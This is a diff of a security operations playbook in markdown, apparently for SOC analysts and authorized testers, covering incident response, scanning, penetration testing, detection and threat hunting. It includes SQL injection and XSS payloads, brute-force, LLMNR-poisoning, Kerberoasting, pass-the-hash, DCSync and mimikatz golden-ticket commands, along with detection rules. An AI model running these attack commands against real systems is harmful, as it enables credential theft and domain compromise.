@@ -1,52 +1,63 @@
-# Cybersecurity Operational Playbooks
-## Practical Field Guide for Daily Security Operations
+# 🛡️ Cybersecurity Operational Playbooks
 
----
+<a id="practical-field-guide-for-daily-security-operations"></a>
+
+**Practical Field Guide for Daily Security Operations**
+
+**⚡ Jump to:** [Quick Reference Cards](#-quick-reference-cards) · [Checklist Templates](#️-checklist-templates)
 
 ## 🎯 Purpose
+
 A day-to-day operational reference spanning six core security functions - incident response, vulnerability assessment, penetration testing, network security, malware analysis, and threat hunting - built around specific, named scenarios (e.g., "Suspected Account Compromise") rather than abstract methodology.
 
 ## ⚙️ Function
+
 Each of the six sections contains multiple standalone playbooks, each triggered by a specific indicator (e.g., a SIEM alert type) and structured as: trigger indicators → immediate actions → investigation steps → containment/remediation → closure criteria. Unlike `NetworkAuditPlayBook.md` (one long engagement procedure) or the Purple Team files (attack/detect exercises), this file is a **library of discrete, independently-triggerable playbooks** - pull out exactly the one matching your current alert.
 
 ## 🏆 Goal
+
 Give a security operations team a single field guide covering the most common day-to-day scenarios across all six domains, so an analyst doesn't need to hunt across six different documents mid-incident.
 
 ## 📋 When To Use
+
 - A specific alert or trigger fires and you need the matching playbook fast (check the Table of Contents for the closest match)
 - Building or standardizing SOC runbooks across a team
 - Cross-training analysts on domains outside their usual specialty (e.g., a network analyst covering malware triage)
 
----
+<a id="table-of-contents"></a>
+## 📑 Table Of Contents
 
-# Table of Contents
-1. [Incident Response Playbooks](#incident-response-playbooks)
-2. [Vulnerability Assessment Playbooks](#vulnerability-assessment-playbooks)
-3. [Penetration Testing Playbooks](#penetration-testing-playbooks)
-4. [Network Security Playbooks](#network-security-playbooks)
-5. [Malware Analysis Playbooks](#malware-analysis-playbooks)
-6. [Threat Hunting Playbooks](#threat-hunting-playbooks)
+- [Incident Response Playbooks](#-incident-response-playbooks)
+- [Vulnerability Assessment Playbooks](#-vulnerability-assessment-playbooks)
+- [Penetration Testing Playbooks](#-penetration-testing-playbooks)
+- [Network Security Playbooks](#️-network-security-playbooks)
+- [Malware Analysis Playbooks](#-malware-analysis-playbooks)
+- [Threat Hunting Playbooks](#-threat-hunting-playbooks)
+- [Quick Reference Cards](#-quick-reference-cards)
+- [Automation Scripts](#-automation-scripts)
+- [Checklist Templates](#️-checklist-templates)
+- [Emergency Response Contacts](#-emergency-response-contacts)
+- [See Also](#-see-also)
 
----
-
-# Incident Response Playbooks
+<a id="incident-response-playbooks"></a>
+## 🚨 Incident Response Playbooks
 
 ![Operational incident playbooks require evidence-based triage, approved and proportionate containment and verification before declaring recovery](../assets/diagrams/incident-casebook-scope-evidence-action-approval.svg)
 
 *Conceptual incident workflow.* The time windows below are **illustrative exercise targets**, not mandated SLAs, validated containment durations or regulatory notification deadlines. Decision makers must apply incident severity, preservation requirements, safety, operational impact and applicable law. See [NIST SP 800-61 Rev. 3](https://csrc.nist.gov/pubs/sp/800/61/r3/final) and the [enhanced incident response playbook](BlueTeam_IncResp_Enhanced.md). Checklist boxes inside fenced blocks are **not shell commands** and should not be pasted into a terminal.
 
-## PLAYBOOK 1: Suspected Account Compromise
+### Playbook 1: Suspected Account Compromise
 
-### Trigger Indicators
+#### Trigger Indicators
 - Unusual login locations/times
 - Password reset requests
 - Suspicious email activity
 - Multi-factor authentication alerts
 - Reports of unauthorized access
 
-### Response Steps
+#### Response Steps
 
-#### Phase 1: Immediate Actions (0-15 minutes)
+##### Phase 1: Immediate Actions (0-15 Minutes)
 ```
 □ Confirm incident with affected user
 □ Document initial report (who, what, when, where)
@@ -55,7 +66,7 @@ Give a security operations team a single field guide covering the most common da
 □ Take initial screenshots
 ```
 
-#### Phase 2: Containment (15-60 minutes)
+##### Phase 2: Containment (15-60 Minutes)
 ```
 □ Disable/suspend compromised account
 □ Reset password for affected account
@@ -67,7 +78,7 @@ Give a security operations team a single field guide covering the most common da
 □ Identify lateral movement attempts
 ```
 
-#### Phase 3: Investigation (1-4 hours)
+##### Phase 3: Investigation (1-4 Hours)
 ```text
 # Email investigation
 □ Check email rules and filters
@@ -88,7 +99,7 @@ Give a security operations team a single field guide covering the most common da
 □ Lateral movement attempts
 ```
 
-#### Phase 4: Eradication (2-8 hours)
+##### Phase 4: Eradication (2-8 Hours)
 ```
 □ Remove malicious email rules
 □ Remove unauthorized delegates
@@ -99,7 +110,7 @@ Give a security operations team a single field guide covering the most common da
 □ Force sign-out all devices
 ```
 
-#### Phase 5: Recovery (4-24 hours)
+##### Phase 5: Recovery (4-24 Hours)
 ```
 □ Restore account with new credentials
 □ Re-enable MFA with new device
@@ -110,7 +121,7 @@ Give a security operations team a single field guide covering the most common da
 □ User re-authentication training
 ```
 
-#### Phase 6: Post-Incident (1-7 days)
+##### Phase 6: Post-Incident (1-7 Days)
 ```
 □ Complete incident report
 □ Timeline documentation
@@ -121,9 +132,9 @@ Give a security operations team a single field guide covering the most common da
 □ Close incident ticket
 ```
 
-### Investigation Queries
+#### Investigation Queries
 
-#### Microsoft 365 / Microsoft Entra ID
+##### Microsoft 365 / Microsoft Entra ID
 ```powershell
 # Recent sign-ins
 Get-MgAuditLogSignIn -Filter "userPrincipalName eq 'user@example.test'" | Select-Object CreatedDateTime, UserPrincipalName, IPAddress, Location, Status
@@ -138,7 +149,7 @@ Search-UnifiedAuditLog -StartDate (Get-Date).AddDays(-7) -EndDate (Get-Date) -Us
 # UpdateInboxRules = rules created, modified, or removed from the Outlook client
 ```
 
-#### Linux Systems
+##### Linux Systems
 ```bash
 # Authentication logs
 grep "user" /var/log/auth.log
@@ -151,7 +162,7 @@ sed -n '1,200p' /home/user/.bash_history  # Read a working copy; don't import hi
 find /home/user -type f -mtime -7
 ```
 
-#### Windows Systems
+##### Windows Systems
 ```powershell
 # Event log analysis
 Get-WinEvent -FilterHashtable @{LogName='Security'; ID=4624,4625} -MaxEvents 500 | Where-Object { $_.Message -like '*username*' }
@@ -165,9 +176,9 @@ Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_hi
 
 ---
 
-## PLAYBOOK 2: Ransomware Incident
+### Playbook 2: Ransomware Incident
 
-### Trigger Indicators
+#### Trigger Indicators
 - Multiple files encrypted with unusual extensions
 - Ransom notes appearing on systems
 - Inability to access files
@@ -175,9 +186,9 @@ Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_hi
 - Network share encryption
 - Performance degradation
 
-### Response Steps
+#### Response Steps
 
-#### Phase 1: Immediate Actions (0-5 minutes) ⚠️ CRITICAL
+##### Phase 1: Immediate Actions (0-5 Minutes) ⚠️ Critical
 ```
 □ Avoid unplanned reboots; incident lead decides based on safety, encryption/key state and volatile-evidence needs
 □ Isolate infected systems from network (pull cable)
@@ -186,7 +197,7 @@ Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_hi
 □ Document everything with timestamps
 ```
 
-#### Phase 2: Containment (5-30 minutes)
+##### Phase 2: Containment (5-30 Minutes)
 ```
 □ Identify patient zero
 □ Isolate all affected systems
@@ -199,7 +210,7 @@ Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_hi
 □ Disconnect backups from network
 ```
 
-#### Phase 3: Assessment (30 minutes - 2 hours)
+##### Phase 3: Assessment (30 Minutes - 2 Hours)
 ```text
 # Identify scope
 □ Number of affected systems
@@ -219,7 +230,7 @@ Get-Content "$env:APPDATA\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_hi
 □ Event logs
 ```
 
-#### Phase 4: Identification
+##### Phase 4: Identification
 
 **The following is an analyst checklist, not executable Bash.** Do not upload case materials automatically. Review disclosure, privacy and contractual restrictions before sharing any samples.
 
@@ -236,7 +247,7 @@ strings encrypted_file | head -50
 exiftool encrypted_file
 ```
 
-#### Phase 5: Eradication
+##### Phase 5: Eradication
 
 **Procedure checklist, not executable Bash:** Remediation choices should be evidence-led and authorized; do not destroy potential forensic evidence by default.
 
@@ -266,7 +277,7 @@ reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run
 schtasks /query /fo LIST /v
 ```
 
-#### Phase 6: Recovery
+##### Phase 6: Recovery
 ```text
 # Restore from backups
 □ Verify backup integrity
@@ -295,7 +306,7 @@ photorec /dev/sda1
 testdisk /dev/sda
 ```
 
-#### Phase 7: Post-Incident
+##### Phase 7: Post-Incident
 ```
 □ Complete forensic analysis
 □ Root cause analysis
@@ -309,7 +320,7 @@ testdisk /dev/sda
 □ Insurance notification
 ```
 
-### Prevention Checklist
+#### Prevention Checklist
 ```
 □ Regular offline backups (3-2-1 rule)
 □ Endpoint protection with behavior analysis
@@ -327,9 +338,9 @@ The CISA 3-2-1 rule is "3 copies of important files", "2 different types of stor
 
 ---
 
-## PLAYBOOK 3: Data Breach Response
+### Playbook 3: Data Breach Response
 
-### Trigger Indicators
+#### Trigger Indicators
 - Unusual data transfers
 - Database dumps detected
 - Credentials found on dark web
@@ -337,9 +348,9 @@ The CISA 3-2-1 rule is "3 copies of important files", "2 different types of stor
 - Suspicious database queries
 - Data appearing on breach sites
 
-### Response Steps
+#### Response Steps
 
-#### Phase 1: Detection & Initial Assessment (0-1 hour)
+##### Phase 1: Detection & Initial Assessment (0-1 Hour)
 ```
 □ Confirm breach indicators
 □ Identify data classification level
@@ -350,7 +361,7 @@ The CISA 3-2-1 rule is "3 copies of important files", "2 different types of stor
 □ Begin timeline documentation
 ```
 
-#### Phase 2: Containment (1-4 hours)
+##### Phase 2: Containment (1-4 Hours)
 ```
 □ Isolate affected systems
 □ Block unauthorized access
@@ -361,7 +372,7 @@ The CISA 3-2-1 rule is "3 copies of important files", "2 different types of stor
 □ Secure backup systems
 ```
 
-#### Phase 3: Investigation (4-48 hours)
+##### Phase 3: Investigation (4-48 Hours)
 ```text
 # Data analysis
 □ What data was accessed?
@@ -393,7 +404,7 @@ grep -i "SELECT.*FROM" /var/log/mysql/mysql.log
 grep -i "DUMP" /var/log/mysql/mysql.log
 ```
 
-#### Phase 4: Eradication (24-72 hours)
+##### Phase 4: Eradication (24-72 Hours)
 ```
 □ Remove attacker access
 □ Patch all vulnerabilities
@@ -403,7 +414,7 @@ grep -i "DUMP" /var/log/mysql/mysql.log
 □ Implement security controls
 ```
 
-#### Phase 5: Recovery (3-7 days)
+##### Phase 5: Recovery (3-7 Days)
 ```
 □ Restore systems from clean backups
 □ Verify data integrity
@@ -413,7 +424,7 @@ grep -i "DUMP" /var/log/mysql/mysql.log
 □ Monitor for re-compromise
 ```
 
-#### Phase 6: Notification & Compliance (case-specific legal deadline)
+##### Phase 6: Notification & Compliance (Case-Specific Legal Deadline)
 
 **Important distinction:** Under [GDPR Article 33](https://eur-lex.europa.eu/eli/reg/2016/679/oj), controllers generally notify a competent supervisory authority without undue delay and, where feasible, within 72 hours **after becoming aware of a reportable personal-data breach**; exceptions and reasons for delays apply. [Article 34](https://eur-lex.europa.eu/eli/reg/2016/679/oj) separately requires communication to affected individuals **without undue delay** where the specified high-risk threshold is met, subject to exceptions. Not every security incident is a reportable personal-data breach. Do not interpret this checklist as legal advice or a fixed deadline for all recipients.
 ```
@@ -440,7 +451,7 @@ grep -i "DUMP" /var/log/mysql/mysql.log
   - Contact information for questions
 ```
 
-#### Phase 7: Post-Incident (1-30 days)
+##### Phase 7: Post-Incident (1-30 Days)
 ```
 □ Forensic analysis report
 □ Root cause analysis
@@ -453,7 +464,7 @@ grep -i "DUMP" /var/log/mysql/mysql.log
 □ Final incident report
 ```
 
-### Breach Investigation Queries
+#### Breach Investigation Queries
 
 ```sql
 -- Suspicious database activity
@@ -472,20 +483,19 @@ GROUP BY username
 HAVING COUNT(*) > 10;
 ```
 
----
+<a id="vulnerability-assessment-playbooks"></a>
+## 🎯 Vulnerability Assessment Playbooks
 
-# Vulnerability Assessment Playbooks
+### Playbook 4: Internal Network Assessment
 
-## PLAYBOOK 4: Internal Network Assessment
-
-### Objective
+#### Objective
 Identify vulnerabilities in internal network infrastructure
 
-### Scope Definition
+#### Scope Definition
 
 Before scanning, confirm the approved CIDR, excluded hosts, ports, rate, timeframe, monitoring contacts, and stop conditions. The block below uses the documentation-only TEST-NET range `192.0.2.0/24`; replace it only with a range explicitly assigned to this assessment.
 
-### Phase 1: Network Discovery (1-2 hours)
+#### Phase 1: Network Discovery (1-2 Hours)
 ```bash
 # Documentation-only placeholder; set to a validated, approved CIDR before use.
 TARGET_CIDR="192.0.2.0/24"
@@ -503,7 +513,7 @@ nmap -sV -T2 -p 22,80,443,445 target_host -oA service_scan
 # Use a detailed scan only for a specifically approved target and port range.
 ```
 
-### Phase 2: Service Enumeration (2-4 hours)
+#### Phase 2: Service Enumeration (2-4 Hours)
 ```bash
 # SMB enumeration
 enum4linux -a target_host
@@ -529,7 +539,7 @@ dig @dns_server domain.com AXFR
 dnsrecon -d domain.com
 ```
 
-### Phase 3: Vulnerability Scanning (2-6 hours)
+#### Phase 3: Vulnerability Scanning (2-6 Hours)
 ```bash
 # Nmap NSE vulnerability scan
 nmap --script vuln target_host -oA vuln_scan
@@ -545,7 +555,7 @@ testssl.sh https://target_host
 sslscan target_host
 ```
 
-### Phase 4: Manual Testing (4-8 hours)
+#### Phase 4: Manual Testing (4-8 Hours)
 ```bash
 # Web application testing
 gobuster dir -u http://target -w /usr/share/wordlists/dirb/common.txt
@@ -564,7 +574,7 @@ sqlmap -u "http://target/page?id=1" --dbs
 # Check for path traversal
 ```
 
-### Phase 5: Analysis & Prioritization (2-4 hours)
+#### Phase 5: Analysis & Prioritization (2-4 Hours)
 ```
 Risk Matrix:
 ┌─────────────┬──────────┬──────────┬──────────┐
@@ -591,7 +601,7 @@ Prioritization criteria:
 □ Business impact
 ```
 
-### Phase 6: Reporting (4-8 hours)
+#### Phase 6: Reporting (4-8 Hours)
 ```
 Report Structure:
 □ Executive Summary
@@ -623,9 +633,9 @@ Report Structure:
   - Screenshots
 ```
 
-### Common Vulnerability Checks
+#### Common Vulnerability Checks
 
-#### Critical Findings
+##### Critical Findings
 ```bash
 # Check for MS17-010 (EternalBlue)
 nmap -p 445 --script smb-vuln-ms17-010 target
@@ -644,7 +654,7 @@ nmap -p 8080 --script http-vuln-cve2021-44228 target
 nmap -p 80 --script http-shellshock --script-args uri=/cgi-bin/test.sh target
 ```
 
-#### High Findings
+##### High Findings
 ```bash
 # Default credentials
 hydra -C default-creds.txt target protocol
@@ -662,12 +672,12 @@ smbclient -L //target -N
 
 ---
 
-## PLAYBOOK 5: External Perimeter Assessment
+### Playbook 5: External Perimeter Assessment
 
-### Objective
+#### Objective
 Assess external-facing systems and identify attack surface
 
-### Phase 1: Asset Discovery (1-3 hours)
+#### Phase 1: Asset Discovery (1-3 Hours)
 ```bash
 # Subdomain enumeration
 subfinder -d domain.com -o subdomains.txt
@@ -690,7 +700,7 @@ curl -s "https://crt.sh/?q=%25.domain.com&output=json" | jq -r '.[].name_value' 
 shodan search "org:\"Company Name\""
 ```
 
-### Phase 2: Port Scanning (2-4 hours)
+#### Phase 2: Port Scanning (2-4 Hours)
 ```bash
 # Quick scan of common ports
 nmap -sS -T4 -Pn -p 80,443,22,21,25,3389,8080,8443 target -oA quick
@@ -702,10 +712,10 @@ nmap -sS -T4 -Pn -p- target -oA fullscan
 nmap -sV -sC -p $(cat ports.txt) target -oA detailed
 ```
 
-### Phase 3: Web Application Assessment (4-8 hours)
+#### Phase 3: Web Application Assessment (4-8 Hours)
 Use the [web assessment guide](../WebAppSecurity/methodology.md) to document permitted endpoints, technology evidence and known uncertainties before validation.
 
-### Phase 4: Email Security Assessment (1-2 hours)
+#### Phase 4: Email Security Assessment (1-2 Hours)
 ```bash
 # SPF record check
 dig example.test TXT | grep spf
@@ -720,7 +730,7 @@ dig default._domainkey.example.test TXT
 dig example.test MX
 ```
 
-### Phase 5: Cloud Asset Discovery (2-4 hours)
+#### Phase 5: Cloud Asset Discovery (2-4 Hours)
 ```bash
 # AWS S3 buckets
 aws s3 ls s3://company-name --no-sign-request
@@ -739,7 +749,7 @@ grep -r "api_key\|apikey\|api-key" source_code/
 grep -r "secret\|password\|token" source_code/
 ```
 
-### Phase 6: Information Leakage Check (2-3 hours)
+#### Phase 6: Information Leakage Check (2-3 Hours)
 ```bash
 # Google dorking
 site:example.test filetype:pdf
@@ -757,7 +767,7 @@ site:example.test ext:sql | ext:txt | ext:log
 # Search for employee emails
 ```
 
-### Deliverables Checklist
+#### Deliverables Checklist
 ```
 □ Asset inventory (IPs, domains, subdomains)
 □ Open ports and services
@@ -769,13 +779,12 @@ site:example.test ext:sql | ext:txt | ext:log
 □ Remediation recommendations
 ```
 
----
+<a id="penetration-testing-playbooks"></a>
+## 🧪 Penetration Testing Playbooks
 
-# Penetration Testing Playbooks
+### Playbook 6: Web Application Penetration Test
 
-## PLAYBOOK 6: Web Application Penetration Test
-
-### Phase 1: Information Gathering
+#### Phase 1: Information Gathering
 ```bash
 # Application mapping
 □ Identify entry points
@@ -790,7 +799,7 @@ whatweb -a 3 https://example.test
 # BuiltWith is a web service: https://builtwith.com/example.test
 ```
 
-### Phase 2: Authentication Testing
+#### Phase 2: Authentication Testing
 ```bash
 # Test for:
 □ Weak password policy
@@ -813,12 +822,12 @@ hydra -l admin -P passwords.txt example.test https-post-form "/login:username=^U
 
 **Canonical reference:** [Session & token lifecycle](../WebAppSecurity/session-and-token-lifecycle.md) covers cookie attributes, rotation, timeouts and logout.
 
-### Phase 3: Authorization Testing
+#### Phase 3: Authorization Testing
 Use synthetic identities and known test objects. Record the expected access decision, observed response and whether application state changed. Follow the [authorization test plan](../WebAppSecurity/methodology.md).
 
-### Phase 4: Input Validation Testing
+#### Phase 4: Input Validation Testing
 
-#### SQL Injection
+##### SQL Injection
 ```sql
 # Authentication bypass
 ' OR '1'='1'--
@@ -841,7 +850,7 @@ admin'--
 ' OR SLEEP(5)--
 ```
 
-#### XSS Testing
+##### XSS Testing
 ```html
 # Reflected XSS
 <script>alert('XSS')</script>
@@ -856,10 +865,10 @@ admin'--
 # Test with: #<script>alert('XSS')</script>
 ```
 
-#### Command Injection
+##### Command Injection
 Review how input reaches an interpreter, verify parameterization or fixed argument construction and confirm that rejected inputs leave application state unchanged. See the [OWASP control guide](../WebAppSecurity/owasp-top-10.md).
 
-#### File Upload Vulnerabilities
+##### File Upload Vulnerabilities
 ```
 Test cases:
 □ PHP web shell (shell.php)
@@ -871,7 +880,7 @@ Test cases:
 □ Malicious file content
 ```
 
-### Phase 5: Business Logic Testing
+#### Phase 5: Business Logic Testing
 ```
 Test for:
 □ Payment bypass
@@ -884,7 +893,7 @@ Test for:
 □ Quantity manipulation
 ```
 
-### Phase 6: Client-Side Testing
+#### Phase 6: Client-Side Testing
 ```javascript
 # Local storage inspection
 localStorage
@@ -901,7 +910,7 @@ document.cookie
 - Debug code
 ```
 
-### Test Report Template
+#### Test Report Template
 
 The fields in this fenced example are **intentional fill-in values**, not completed findings. Replace each bracketed field with evidence from an authorized assessment. If no CVE or CWE applies, write **Not applicable / not established** rather than inventing an identifier. Never publish real client URLs, credentials, or screenshots in this repository. Validate severity against the relevant CVSS version and the environment's actual impact.
 
@@ -944,9 +953,9 @@ The fields in this fenced example are **intentional fill-in values**, not comple
 
 ---
 
-## PLAYBOOK 7: Active Directory Penetration Test
+### Playbook 7: Active Directory Penetration Test
 
-### Phase 1: Initial Compromise
+#### Phase 1: Initial Compromise
 ```bash
 # Assuming network access obtained
 
@@ -958,7 +967,7 @@ nxc smb 192.168.1.0/24   # NetExec (nxc); CrackMapExec is archived
 nmap -p 88,389,636 192.168.1.0/24
 ```
 
-### Phase 2: Enumeration
+#### Phase 2: Enumeration
 ```bash
 # Without credentials
 enum4linux -a dc_ip
@@ -974,7 +983,7 @@ nxc smb dc_ip -u username -p password --shares
 bloodhound-python -d domain.com -u username -p password -ns dc_ip -c All
 ```
 
-### Phase 3: Credential Harvesting
+#### Phase 3: Credential Harvesting
 ```bash
 # LLMNR/NBT-NS poisoning
 responder -I eth0 -v   # Responder 3.2.x has no -r/-f options; add -w only if rogue WPAD is in scope
@@ -989,7 +998,7 @@ impacket-GetUserSPNs domain.com/username:password -dc-ip dc_ip -request
 impacket-GetNPUsers domain.com/ -usersfile users.txt -dc-ip dc_ip
 ```
 
-### Phase 4: Lateral Movement
+#### Phase 4: Lateral Movement
 ```bash
 # Pass the hash
 nxc smb 192.168.1.0/24 -u username -H ntlm_hash --local-auth
@@ -1004,7 +1013,7 @@ impacket-wmiexec domain/username:password@target_ip
 nxc smb 192.168.1.0/24 -u username -p password --local-auth
 ```
 
-### Phase 5: Privilege Escalation
+#### Phase 5: Privilege Escalation
 ```bash
 # Find Domain Admins
 net group "Domain Admins" /domain
@@ -1020,7 +1029,7 @@ lsadump::sam
 lsadump::secrets
 ```
 
-### Phase 6: Domain Dominance
+#### Phase 6: Domain Dominance
 ```bash
 # DCSync attack
 impacket-secretsdump domain/username:password@dc_ip
@@ -1032,7 +1041,7 @@ mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:S-1-5-21
 mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:S-1-5-21-... /target:service.domain.com /service:cifs /rc4:hash /ptt
 ```
 
-### Common AD Attacks Checklist
+#### Common AD Attacks Checklist
 ```
 □ LLMNR/NBT-NS poisoning
 □ SMB relay
@@ -1052,15 +1061,14 @@ mimikatz # kerberos::golden /user:Administrator /domain:domain.com /sid:S-1-5-21
 □ DCShadow
 ```
 
----
+<a id="network-security-playbooks"></a>
+## 🛡️ Network Security Playbooks
 
-# Network Security Playbooks
+### Playbook 8: Network Intrusion Detection
 
-## PLAYBOOK 8: Network Intrusion Detection
+#### Detection Use Cases
 
-### Detection Use Cases
-
-#### Port Scanning Detection
+##### Port Scanning Detection
 ```text
 # Snort rule
 # Snort 3 removed the rule-level "threshold" option (replaced by event_filter); detection_filter works in Snort 2.9 and Snort 3
@@ -1073,7 +1081,7 @@ alert tcp any any -> $HOME_NET any (msg:"Possible Port Scan"; flags:S; detection
 tcpdump -nn -r pcap_file 'tcp[tcpflags] & tcp-syn != 0'
 ```
 
-#### Brute Force Detection
+##### Brute Force Detection
 ```bash
 # SSH brute force
 # Extract the IP by keyword; fixed awk columns shift with 'invalid user' lines and RFC 3339 timestamps
@@ -1089,7 +1097,7 @@ iptables -A INPUT -s attacker_ip -j DROP
 ufw deny from attacker_ip
 ```
 
-#### Data Exfiltration Detection
+##### Data Exfiltration Detection
 ```text
 # Large outbound transfers (per-conversation byte totals; sort by bytes and review non-10.0.0.0/8 peers)
 tshark -r pcap_file -q -z conv,ip
@@ -1106,7 +1114,7 @@ netstat -ant | awk '{print $5}' | cut -d: -f1 | sort | uniq -c | sort -nr
 tshark -r capture.pcap -Y "dns" -T fields -e dns.qry.name | sort | uniq -c | sort -nr
 ```
 
-#### Malware C2 Detection
+##### Malware C2 Detection
 ```text
 # Indicators
 - Beaconing (regular intervals)
@@ -1124,9 +1132,9 @@ netstat -anp | grep ESTABLISHED
 ss -tulpn
 ```
 
-### Network Monitoring Tools
+#### Network Monitoring Tools
 
-#### Zeek (Bro)
+##### Zeek (Bro)
 ```bash
 # Start Zeek
 zeek -i eth0 local
@@ -1142,7 +1150,7 @@ zeek -r capture.pcap
 # ssl.log - SSL/TLS connections
 ```
 
-#### Wireshark Filters
+##### Wireshark Filters
 ```
 # HTTP traffic
 http
@@ -1169,13 +1177,12 @@ ftp || telnet || rsh
 http.request.method == "POST" || ftp-data
 ```
 
----
+<a id="malware-analysis-playbooks"></a>
+## 🦠 Malware Analysis Playbooks
 
-# Malware Analysis Playbooks
+### Playbook 9: Malware Triage & Analysis
 
-## PLAYBOOK 9: Malware Triage & Analysis
-
-### Phase 1: Isolation & Collection
+#### Phase 1: Isolation & Collection
 ```text
 □ Isolate infected system
 □ Document system state
@@ -1185,7 +1192,7 @@ http.request.method == "POST" || ftp-data
 □ Set up analysis environment
 ```
 
-### Phase 2: Static Analysis
+#### Phase 2: Static Analysis
 ```bash
 # File information
 file malware.exe
@@ -1204,7 +1211,7 @@ sha256sum malware.exe
 # Upload hash, not file (to avoid submission)
 ```
 
-### Phase 3: Behavioral Analysis (Sandbox)
+#### Phase 3: Behavioral Analysis (Sandbox)
 ```text
 # Recommended sandboxes:
 - CAPEv2 / Cuckoo3 (Cuckoo Sandbox 2.x is legacy and unmaintained)
@@ -1221,7 +1228,7 @@ sha256sum malware.exe
 □ Persistence mechanisms
 ```
 
-### Phase 4: Network Analysis
+#### Phase 4: Network Analysis
 ```bash
 # Capture traffic
 tcpdump -i eth0 -w malware_traffic.pcap
@@ -1237,7 +1244,7 @@ wireshark malware_traffic.pcap
 - IP addresses
 ```
 
-### Phase 5: Dynamic Analysis
+#### Phase 5: Dynamic Analysis
 ```bash
 # Windows monitoring
 # Process Monitor (Procmon)
@@ -1253,7 +1260,7 @@ tcpdump -i any -w capture.pcap &
 ./malware
 ```
 
-### Indicators of Compromise (IOCs)
+#### Indicators Of Compromise (IOCs)
 ```
 Extract and document:
 □ File hashes
@@ -1268,24 +1275,23 @@ Extract and document:
 □ User agents
 ```
 
----
+<a id="threat-hunting-playbooks"></a>
+## 🎯 Threat Hunting Playbooks
 
-# Threat Hunting Playbooks
+### Playbook 10: Lateral Movement Hunting
 
-## PLAYBOOK 10: Lateral Movement Hunting
-
-### Hunt Hypothesis
+#### Hunt Hypothesis
 "Attackers who have gained initial access will attempt lateral movement using SMB, WMI, or PSExec"
 
-### Data Sources
+#### Data Sources
 - Windows Event Logs (Security, System, PowerShell)
 - Network traffic (NetFlow, Zeek)
 - EDR telemetry
 - Sysmon logs
 
-### Hunting Queries
+#### Hunting Queries
 
-#### Windows Event Logs
+##### Windows Event Logs
 ```powershell
 # Logon Type 3 (Network logon)
 Get-WinEvent -FilterHashtable @{LogName='Security';ID=4624} | Where-Object {$_.Message -like "*Logon Type:			3*"}
@@ -1300,7 +1306,7 @@ Get-WinEvent -FilterHashtable @{LogName='System';ID=7045} | Where-Object {$_.Mes
 Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-PowerShell/Operational';ID=4104}
 ```
 
-#### Sysmon Queries
+##### Sysmon Queries
 ```powershell
 # Process creation
 # Event Log XPath has no contains(); filter by ID in XPath and match text in PowerShell
@@ -1310,7 +1316,7 @@ Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" -FilterXPath "*[Sys
 Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" | Where-Object {$_.Id -eq 3 -and $_.Message -match "192.168"}
 ```
 
-### Anomaly Detection
+#### Anomaly Detection
 ```bash
 # Unusual authentication patterns
 - Authentication from workstation to workstation
@@ -1325,7 +1331,7 @@ Get-WinEvent -LogName "Microsoft-Windows-Sysmon/Operational" | Where-Object {$_.
 - Large data transfers between workstations
 ```
 
-### Response Actions
+#### Response Actions
 ```
 If lateral movement detected:
 □ Isolate affected systems
@@ -1338,11 +1344,11 @@ If lateral movement detected:
 
 ---
 
-## PLAYBOOK 11: Persistence Mechanism Hunting
+### Playbook 11: Persistence Mechanism Hunting
 
-### Common Persistence Locations
+#### Common Persistence Locations
 
-#### Windows Registry
+##### Windows Registry
 ```powershell
 # Check autorun keys
 reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
@@ -1357,7 +1363,7 @@ reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\User Shell Fo
 reg query "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon"
 ```
 
-#### Scheduled Tasks
+##### Scheduled Tasks
 ```powershell
 # List all scheduled tasks
 schtasks /query /fo LIST /v
@@ -1369,7 +1375,7 @@ schtasks /query /fo LIST /v | findstr /i /c:"TaskName" /c:"Author" /c:"Task To R
 Get-ScheduledTask | Where-Object {$_.Principal.UserId -ne "SYSTEM"}
 ```
 
-#### Services
+##### Services
 ```powershell
 Get-CimInstance -ClassName Win32_Service |
     Select-Object Name, DisplayName, StartMode, State, PathName
@@ -1377,7 +1383,7 @@ Get-CimInstance -ClassName Win32_Service |
 
 Review service paths with the installed binaries and the actual file and directory ACLs. An unexpected path is a lead that requires corroboration.
 
-#### WMI Event Subscriptions
+##### WMI Event Subscriptions
 ```powershell
 # List WMI subscriptions
 Get-WmiObject -Namespace root\subscription -Class __EventFilter
@@ -1385,9 +1391,9 @@ Get-WmiObject -Namespace root\subscription -Class __EventConsumer
 Get-WmiObject -Namespace root\subscription -Class __FilterToConsumerBinding
 ```
 
-### Linux Persistence
+#### Linux Persistence
 
-#### Cron Jobs
+##### Cron Jobs
 ```bash
 # Check cron for all users
 for user in $(cut -f1 -d: /etc/passwd); do echo "### Cron for $user ###"; crontab -u $user -l; done
@@ -1397,7 +1403,7 @@ cat /etc/crontab
 ls -la /etc/cron.*
 ```
 
-#### Init Scripts
+##### Init Scripts
 ```bash
 # Check startup scripts
 ls -la /etc/init.d/
@@ -1408,18 +1414,17 @@ systemctl list-unit-files
 cat /etc/rc.local
 ```
 
-#### SSH Keys
+##### SSH Keys
 ```bash
 # Check authorized_keys
 find / -name authorized_keys 2>/dev/null
 cat ~/.ssh/authorized_keys
 ```
 
----
+<a id="quick-reference-cards"></a>
+## ⚡ Quick Reference Cards
 
-# Quick Reference Cards
-
-## Linux Command Quick Reference
+### Linux Command Quick Reference
 ```bash
 # System Information
 uname -a                    # Kernel version
@@ -1451,7 +1456,7 @@ cat /etc/passwd           # User accounts
 cat /etc/shadow           # Password hashes
 ```
 
-## Windows Command Quick Reference
+### Windows Command Quick Reference
 ```cmd
 # System Information
 systeminfo                 # System details
@@ -1480,7 +1485,7 @@ sc query                 # Service status
 wmic service list brief  # Service details (or Get-CimInstance Win32_Service)
 ```
 
-## Metasploit Quick Reference
+### Metasploit Quick Reference
 ```bash
 # Basic Commands
